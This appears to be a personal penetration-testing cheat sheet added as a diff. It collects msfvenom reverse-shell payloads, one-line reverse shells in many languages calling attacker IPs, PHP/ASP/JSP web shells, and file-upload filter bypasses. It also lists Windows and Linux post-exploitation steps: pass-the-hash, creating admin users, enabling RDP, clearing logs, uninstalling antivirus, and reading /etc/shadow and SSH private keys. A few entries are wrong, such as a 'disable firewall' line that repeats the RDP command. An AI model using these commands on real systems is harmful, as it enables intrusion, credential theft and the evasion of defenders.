@@ -1,0 +1,393 @@
+jail breaking,os-shells,reverse-shell,file upload bypass methods,windows pv,linux pv
+
+python -m SimpleHTTPServer 80
+root@kali:~# tail -f /var/log/apache2/access.log	--log file monitoring
+
+1) Python TTY Shell Trick
+python -c 'import pty;pty.spawn("/bin/bash")'
+echo os.system('/bin/bash')
+
+2)Spawn Interactive sh shell
+/bin/sh -i
+
+3)Spawn Perl TTY Shell
+exec "/bin/sh";
+perl —e 'exec "/bin/sh";'
+
+4)Spawn Ruby TTY Shell 
+exec "/bin/sh"
+
+5) Spawn Lua TTY Shell
+os.execute('/bin/sh')
+
+6)  Spawn TTY Shell from Vi
+:!bash
+:set shell=/bin/bash:shell
+
+7) Spawn TTY Shell NMAP
+!sh
+
+8)ssh login :bash
+
+9)
+
+-------------------------------os-shells-------------------------
+
+Linux:		msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f elf > shell.elf
+Windows:	msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f exe > shell.exe
+Mac		msfvenom -p osx/x86/shell_reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f macho > shell.macho
+
+Web payloads
+
+PHP:		msfvenom -p php/meterpreter_reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f raw > shell.php
+ASP:		msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f asp > shell.asp
+JSP:		msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f raw > shell.jsp
+WAR:		msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.11.0.221 LPORT=4444 -f war > shell.war		-->jar -xvf shell.war
+
+Scripting Payloads
+
+Python:		msfvenom -p cmd/unix/reverse_python LHOST=10.11.0.221 LPORT=4444 -f raw > shell.py
+Bash:		msfvenom -p cmd/unix/reverse_bash LHOST=10.11.0.221 LPORT=4444 -f raw > shell.sh
+Perl		msfvenom -p cmd/unix/reverse_perl LHOST=10.11.0.221 LPORT=4444 -f raw > shell.pl
+c language       msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.1.228 lport=4444 -f c > 123.c
+And I'm cross compiling on kali linux with:
+x86_64-w64-mingw32-gcc rev_shell.c -o rev_shell.exe
+
+Shellcode
+
+Linux Based Shellcode:		msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=[IP] LPORT=[PORT] -f [LANGUAGE]
+Windows Based Shellcode:	msfvenom -p windows/meterpreter/reverse_tcp LHOST=[IP] LPORT=[PORT] -f [LANGUAGE]
+Mac Based Shellcode:		msfvenom -p osx/x86/shell_reverse_tcp LHOST=[IP] LPORT=[PORT] -f [LANGUAGE]
+
+msfvenom -p windows/meterpreter/reverse_https LHOST=10.11.0.5 LPORT=443 -f exe -o met_https_reverse.exe
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.11.0.221 LPORT=4444 exitfunc=thread X > xxx.gif
+
+use exploit/multi/handler
+
+set PAYLOAD [PAYLOAD_NAME] -->payload should be same your shell file
+
+set LHOST 10.11.0.221
+
+set LPORT 4444	
+
+set ExitOnSession false
+
+exploit -j -z
+
+----------------------------------------one line Reverse Shell ----------------------------------------
+
+<?php echo system($_REQUEST['ipp']); ?>
+<?php echo shell_exec($GET['e']); ?>		--> ?e=id
+
+<?php echo shell_exec($_GET['e'].' 2>&1'); ?>
+
+<?php echo shell_exec("ipconfig");?>
+
+php -r '$sock=fsockopen("10.11.0.221",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
+(Assumes TCP uses file descriptor 3. If it doesn't work, try 4,5, or 6)
+
+<?php exec("/bin/bash -c 'bash -i >& /dev/tcp/10.11.0.221/1234 0>&1'");>
+
+proxy server
+"<?php system($_REQUEST['tb'])?>" 
+
+C:\Program Files\hMailServer\Data" & echo        "<?php echo 'Uploader<br>';echo '<br>';echo '<form action="" method="post" enctype="multipart/form-data" name="uploader" id="uploader">';echo '<input type="file" name="file" size="50"><input name="_upl" type="submit" id="_upl" value="Upload"></form>';if( $_POST['_upl'] == "Upload" ) {if(@copy($_FILES['file']['tmp_name'], $_FILES['file']['name'])) { echo '<b>Upload !!!</b><br><br>'; }else { echo '<b>Upload !!!</b><br><br>'; }}?>" >abc.php
+
+
+192.168.24.76:8080/mail/abc.php?tb=nc 192.168.0.1 1234 -e cmd.exe
+
+ASP
+
+<% eval request("cmd") %>
+
+JSP
+
+<%
+Runtime.getRuntime().exec(request.getParameter("cmd"));
+%>
+
+Bash
+bash -i >& /dev/tcp/10.11.0.221/4444 0>&1
+
+PERL
+
+perl -e 'use Socket;$i="10.11.0.221";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+
+windows
+
+perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"10.11.0.221:1234");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'
+
+Python
+
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.11.0.221",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+Ruby
+
+ruby -rsocket -e'f=TCPSocket.open("10.11.0.221",1234).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+
+Netcat  :   -u (udp)
+
+nc -e /bin/sh 10.11.0.221 4444
+If you have the wrong version of netcat installed, Jeff Price points out here that you might still be able to get your reverse shell back like
+
+
+this:
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.11.0.221 1234 >/tmp/f
+
+
+---------------
+netcat with GAPING_SECURITY_HOLE disabled:  #mknod backpipe p && nc 192.168.1.133 8080 0<backpipe | /bin/bash 1>backpipe
+#nc -n -vv -l 8080
+
+netcat without netcat:
+#/bin/bash -i > /dev/tcp/192.168.1.133/8080 0<&1 2>&1
+#nc -n -vv -l -p 8080
+
+netcat without netcat or /dev/tcp:/dev/tcp not available either? Just use telnet with technique #2.
+
+#mknod backpipe p && telnet 192.168.1.133 8080 0<backpipe | /bin/bash 1>backpipe
+#nc -n -vv -l -p 8080
+
+----------------
+Java
+
+r = Runtime.getRuntime()
+p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/ATTACKING-IP/80;cat <&5 | while read line; do \$line 2>&5 >&5; done"] as String[])
+p.waitFor()
+
+xterm
+
+xterm -display 10.0.0.1:1
+
+ncat reverse shell
+
+nc -e /bin/sh ATTACKING-IP 80
+/bin/sh | nc ATTACKING-IP 80
+rm -f /tmp/p; mknod /tmp/p p && nc ATTACKING-IP 4444 0/tmp/p
+
+Telnet Reverse Shell
+
+rm -f /tmp/p; mknod /tmp/p p && telnet ATTACKING-IP 80 0/tmp/p
+telnet ATTACKING-IP 80 | /bin/bash | telnet ATTACKING-IP 443
+
+--------------------------------------------file upload -----------------------------------------------------------
+
+1.example change shell.php to shell.php%00
+2.Content-Type —>Change the parameter in the request header using Burp, ZAP etc.
+3.Put server executable extensions like file.php5, file.shtml, file.asa, file.cert
+4.Changing letters to capital form file.aSp or file.PHp3
+5.Using trailing spaces and/or dots at the end of the filename like file.asp… … . . .. .. , file.asp , file.asp.
+6.Use of semicolon after the forbidden extension and before the permitted extension example: file.asp;.jpg (Only in IIS 6 or prior)
+7.Upload a file with 2 extensions—> file.php.jpg
+8.Use of null character—> file.asp%00.jpg
+9.Create a file with a forbidden extension —> file.asp:.jpg or file.asp::$data
+
+original images png,php....  upload file and change it from brup-suite req decode to base64 and upload it.
+
+1. Rename xyz.php to xyz.php.txt and upload and then run on browser as /path/xyz.php%00.txt
+2. Rename as .php3 will bypass a simple filter on .php. The file will be executed as php.
+3. Rename as .php.test which will bypass a simple filter on .php and Apache will still use .php as extension; since this configuration it doesn't have handler for .test
+
+Also we can change the "Content-Type" to image/jpg or image/png etc while POSTing the data, if MIME Content-Type based filtering for image files is employed :)
+modify it while uploading using tamperdata or what ever u use to xx.php instead of xx.jpg
+tr.php;.jpg
+
+php phtml, .php, .php3, .php4, .php5, pHp%00 ,pHp3%00,php?%00 ,php,txt  double extension rshell.php.jpg   %00
+asp asp, .aspx ,aSP, aSpx ,aSa, asp%00, aspx%00, asa%00, aSp%00, aSpx%00, aSa%00, asp......, aspx......, asa...... file.asp;.jpg, file.asp;.txt ,file.asp:.txt
+perl .pl, .pm, .cgi, .lib
+jsp .jsp, .jspx, .jsw, .jsv, and .jspf
+Coldfusion .cfm, .cfml, .cfc, .dbm
+
+Bypass using Double Extension
+Invalid Extension Bypass
+
+the special characters such as “;”, “:”, “>”, “<”, “/” ,”\”, additional “.”, “*”, “%”, “$”,
+
+file upload all format
+https://pentestlab.blog/2012/11/29/bypassing-file-upload-restrictions/
+https://null-byte.wonderhowto.com/how-to/bypass-file-upload-restrictions-using-burp-suite-0164148/	(change context-type)
+http://www.hackingarticles.in/5-ways-file-upload-vulnerability-exploitation/
+https://infosecaddicts.com/file-upload-vulnerability/
+https://github.com/fuzzdb-project/fuzzdb/tree/master/attack/file-upload
+
+webshell
+https://github.com/getsecnow/webshell
+
+-----------------------------------------------------------------------------------------------------------------------------------
+
+windows-privdsc-checker,exploitsuggester
+python priviledgechecker
+OS priviledge escalation & OS priviledge escalation based on services
+
+BeRoot,cve 2017 
+default windows exploits
+wce,fgdump for  login to victim 
+
+---------------------------------------------windows priviledge escalation------------------------------------------------------------------
+third party services
+
+tasklist	-->display the services
+netstat -an	-->display the port number and PID running process id
+cron jobs
+filezilla exploits
+filezilla priviledge escalation
+filezilla priviledge escalation fro windows 7 sp1
+windows 7 sp1 priviledge escalation 
+service enumenearation services
+
+ms15-005 proof of concept
+need nc 64 and 32 bit version (wce and fgdump)
+first priarity offsec exploits next github and exploit-db
+
+meterpreter>ps,migrate,systeminfo,tasklist,getprivs,hashdump,background,bgkill,bgkill,download ,upload,rm,portfwd,route,execute,kill,ps,getuid,sysinfo,getdesktop 
+
+Pass the hash
+Get hashes first:
+
+run post/windows/gather/hashdump
+And use them for psexec:
+
+use exploit/windows/smb/psexec
+
+net user <username> <password> /ADD
+net localgroup administrators <username> /ADD
+net localgroup "Remote Desktop Users" username /ADD
+
+Allow RDP
+
+reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+
+Disable the Firewall
+
+reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+
+http://pentest.tonyng.net/meterpreter-pivoting-improved/ 	--meterpreter portforwading
+
+--------------addons---
+Web Developer
+
+Tamper Data
+
+FoxyProxy Standard
+
+User Agent 
+Switcher
+
+PassiveRecon
+
+Wappalyzer
+
+Firebug
+
+HackBar
+
+------------------------------------------windows post exploitation commands -------------------------------
+
+C:\Windows\system32>type %WINDIR%\win.ini
+C:\Windows\system32>type %SYSTEMDRIVE%\boot.ini
+C:\Windows\system32>fsutil fsinfo drives
+C:\Windows\system32>type %WINDIR%\System32\drivers\etc\hosts
+C:\Windows\system32>net view
+C:\Windows\system32>net view /domain
+C:\Windows\system32>net localgroup administrators
+C:\Windows\system32>net user
+C:\Windows\system32>net user anvesh password /add
+C:\Windows\system32>net localgroup administrator /add anvesh
+C:\Windows\system32>reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+C:\Windows\system32>net accounts
+C:\Windows\system32>net share
+C:\Windows\system32>ipconfig /displaydns
+C:\Windows\system32>netstat -r
+C:\Windows\system32>route print
+C:\Windows\system32>netstat -ano
+C:\Windows\system32>netstat -ano | findstr LISTENING
+C:\Windows\system32>netsh diag show all
+C:\Windows\system32>arp -a
+C:\Windows\system32>netsh firewall show state
+To enable windows firewall : netsh firewall set opmode disable
+To disable windows firewall : netsh firewall set opmode disable
+C:\Windows\system32>netsh wlan show interfaces
+C:\Windows\system32>netsh wlan show profiles
+C:\Windows\system32>netsh wlan show drivers
+C:\Windows\system32>netsh wlan show networks
+C:\Windows\system32>netsh wlan show profiles name="MyOffice"
+C:\Windows\system32>sc query
+fgdump.wce
+Deleting Logs
+? wevtutil el (list logs)
+? wevtutil cl <LogName> (Clear specific log)
+? del %WINDIR%\*.log /a /s /q /f
+Uninstalling Software “AntiVirus” (Non interactive)
+? wmic product get name /value (this gets software names)
+? wmic product where name="XXX" call uninstall /Interactive:Off (this uninstalls software)
+
+------------------------------------------linux post exploitation commands -------------------------------
+home directory enumeration 
+wp-config.php	-->mysql credentials
+apache-config.php
+
+id	 jail breaking
+whoami
+hostname
+pwd 
+proof.txt
+ifconfig
+cat /etc/passwd  /etc/shadow	 /etc/issue	/etc/group
+which python
+uname -a
+/sbin/ifconfig -a	cat /etc/network/interfaces		cat /etc/sysconfig/network	communication and networking
+
+cat /etc/profile	
+ps aux			ps -ef						-->application and services
+ls -alh /sbin/		ls -alh /usr/bin/	ps -ef | grep root	-->what application are installed
+
+cat /etc/syslog.conf							-->service(s) settings misconfigured
+cat /etc/chttp.conf
+cat /etc/lighttpd.conf
+cat /etc/cups/cupsd.conf
+cat /etc/inetd.conf
+cat /etc/apache2/apache2.conf
+cat /etc/my.conf
+
+crontab -l								-->What jobs are scheduled
+ls -alh /var/spool/cron
+ls -al /etc/ | grep cron
+ls -al /etc/cron*
+cat /etc/cron*
+cat /etc/at.allow
+cat /etc/at.deny
+cat /etc/cron.allow
+cat /etc/cron.deny
+cat /etc/crontab
+cat /etc/anacrontab
+
+lsof -i									-->users & hosts are communicating with the system
+lsof -i :80
+grep 80 /etc/services
+netstat -antup
+netstat -antpx
+netstat -tulpn
+chkconfig --list
+chkconfig --list | grep
+
+cat ~/.ssh/authorized_keys						-->ssh private keys
+cat ~/.ssh/identity.pub
+cat ~/.ssh/identity
+cat ~/.ssh/id_rsa.pub
+cat ~/.ssh/id_rsa
+cat ~/.ssh/id_dsa.pub
+cat ~/.ssh/id_dsa
+cat /etc/ssh/ssh_config
+cat /etc/ssh/sshd_config
+cat
+/etc/ssh/ssh_host_dsa_key.pub
+cat
+/etc/ssh/ssh_host_dsa_key
+cat
+/etc/ssh/ssh_host_rsa_key.pub
+cat
+/etc/ssh/ssh_host_rsa_key
+cat
+/etc/ssh/ssh_host_key.pub
+cat /etc/ssh/ssh_host_key
+-
